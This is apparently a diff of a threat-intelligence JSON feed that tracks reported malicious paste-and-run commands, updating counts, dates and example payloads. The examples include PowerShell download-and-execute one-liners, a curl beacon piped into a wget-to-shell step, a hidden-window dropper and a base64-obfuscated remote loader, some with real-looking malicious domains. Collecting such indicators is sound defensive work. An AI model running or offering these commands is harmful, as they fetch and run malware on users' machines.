@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 85,
-    "ReportCount": 85,
+    "DistinctPayloadCount": 87,
+    "ReportCount": 87,
     "FirstSeen": "2026-11-25T13:44:20.329000+00:00",
-    "LastSeen": "2026-12-02T05:24:40.356000+00:00",
+    "LastSeen": "2026-12-02T08:48:11.487000+00:00",
     "ReportIds": [
       "cmww6dan60g7a0nml31wlxszd",
       "cmwwbwpru0j9h0nmlgq3fci7c",
@@ -90,10 +90,14 @@
       "cmx44t17h0fd30oml163rb9ib",
       "cmx4fobbl003i0omlf8v0d8v9",
       "cmx4sw78x019d0omlc5gfwn1x",
-      "cmx5olom209ym0oml58cxaomx"
+      "cmx5olom209ym0oml58cxaomx",
+      "cmx5vuu4s0a6b0omlxnwfx5v0",
+      "cmx5vvesc0a720omlmz5ioatn"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/812acd0fcc689972'|iex;",
+      "irm 'browse-gh-codes.beer/ed6b5f0f3118d9a0'|iex;",
+      "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
       "irm 'browse-login[.]info/2b4f13a0ca6dcdfe'|iex;",
       "irm 'browse-login[.]info/4ecdb196ede70a4a'|iex;",
@@ -597,10 +601,10 @@
   },
   {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
-    "DistinctPayloadCount": 7,
-    "ReportCount": 7,
+    "DistinctPayloadCount": 8,
+    "ReportCount": 8,
     "FirstSeen": "2026-11-27T07:53:49.283000+00:00",
-    "LastSeen": "2026-12-02T03:24:49.351000+00:00",
+    "LastSeen": "2026-12-02T08:48:58.334000+00:00",
     "ReportIds": [
       "cmwyoq8bi0i480omli8mkrp4k",
       "cmwz31kbe0igo0oml2iq6jdj3",
@@ -608,12 +612,14 @@
       "cmx1axp5l09zu0omlgg924jx0",
       "cmx22708q01ic0oml5ab8ybod",
       "cmx57jlqx06od0oml9fu8truu",
-      "cmx5kbk0309ot0oml9zaeeado"
+      "cmx5kbk0309ot0oml9zaeeado",
+      "cmx5vwey40a9a0omllfahv5az"
     ],
     "PayloadExamples": [
       "curl -sL -d \"id=03c92c6d-3548-434e-8d4e-829be88cd13f&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fvdspsabha[.]org%2F&os=Linux%20x86_64&lastVisitAt=2026-11-28T19%3A47%3A30.619Z&lastShellAt=2026-11-28T19%3A47%3A30.619Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=19f3ad69-9edf-48fd-bbfd-f57709ea52b9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsingleandmighty[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T03%3A24%3A35.614Z&lastShellAt=2026-12-02T03%3A24%3A35.614Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=450523a1-8869-470a-a865-c3ecd451a7a4&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fstaging[.]smilesbydelivery[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T14%3A33%3A10.700Z&lastShellAt=2026-11-27T14%3A33%3A10.700Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+      "curl -sL -d \"id=528d7c7f-4f54-4385-9790-f33e8cede796&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fblogs[.]theuniquebharat[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T08%3A48%3A44.539Z&lastShellAt=2026-12-02T08%3A48%3A44.539Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=8ea5ff56-2776-4552-a51d-e66caacd12fe&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Frajasulphur[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-29T16%3A32%3A44.926Z&lastShellAt=2026-11-29T16%3A32%3A44.926Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=c3ce6ff9-62d8-4db8-abc8-456006e2de46&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]isuzucorluservis[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T07%3A52%3A28.414Z&lastShellAt=2026-11-27T07%3A52%3A28.414Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=ebae6baf-4f0e-4aab-b10e-98d7b32fc073&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Frowelifestyle[.]com%2Fsustainablesylviestyle%2F&os=Linux%20x86_64&lastVisitAt=2026-12-01T21%3A26%3A55.112Z&lastShellAt=2026-12-01T21%3A26%3A55.112Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
@@ -663,11 +669,10 @@
   {
     "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
     "DistinctPayloadCount": 3,
-    "ReportCount": 6,
-    "FirstSeen": "2026-11-25T08:47:56.450000+00:00",
+    "ReportCount": 5,
+    "FirstSeen": "2026-11-25T22:54:25.415000+00:00",
     "LastSeen": "2026-12-02T02:55:57.262000+00:00",
     "ReportIds": [
-      "cmwvvs4jb0ftx0nml55lbp5mi",
       "cmwwq0pjk06lv0oml745rpk3x",
       "cmwydoc7q0hn80omlhpmp4wd9",
       "cmx0yeb7i03dc0omlo3oqffuo",
@@ -730,12 +735,10 @@
   {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 45,
-    "FirstSeen": "2026-11-25T08:44:59.687000+00:00",
+    "ReportCount": 43,
+    "FirstSeen": "2026-11-25T14:58:07.878000+00:00",
     "LastSeen": "2026-11-26T17:12:23.951000+00:00",
     "ReportIds": [
-      "cmwvvoc4c0fqp0nmll1d42nu5",
-      "cmwvvq22t0frz0nml38p11mni",
       "cmww906yr0gmv0nmlj39zrujh",
       "cmww916jk0gnq0nmlq4t65iu0",
       "cmww9msi40h9z0nmltnw91xnl",
@@ -847,6 +850,20 @@
     ],
     "PayloadExamples": [
       "$url = \"https://secuius[.]com/yIY\";\n$filename = \"Franz.exe\";\n$path = \"$env:TEMP\";\n$archive = Join-Path $path \"d19JSWg2.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit"
+    ]
+  },
+  {
+    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 2,
+    "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
+    "LastSeen": "2026-12-02T08:48:25.852000+00:00",
+    "ReportIds": [
+      "cmx5luhdq09vn0omlx41u0p3g",
+      "cmx5vvpw10a7s0omlyu7z2j38"
+    ],
+    "PayloadExamples": [
+      "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   },
   {
@@ -1081,19 +1098,6 @@
     ],
     "PayloadExamples": [
       "_0475=7c627f1f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2NvZGVzLXZlcmkuYmVlci9wLzQyY2UyOTEzNjU2MWRkYTQ1MTFjZDhmODZiMjg2NTk5ZDBhZmMyOGQ1NjJiOGZiYmJkNDZhNDdmZDU3ZTFiMDYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\""
-    ]
-  },
-  {
-    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-02T04:07:32.041000+00:00",
-    "ReportIds": [
-      "cmx5luhdq09vn0omlx41u0p3g"
-    ],
-    "PayloadExamples": [
-      "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   },
   {
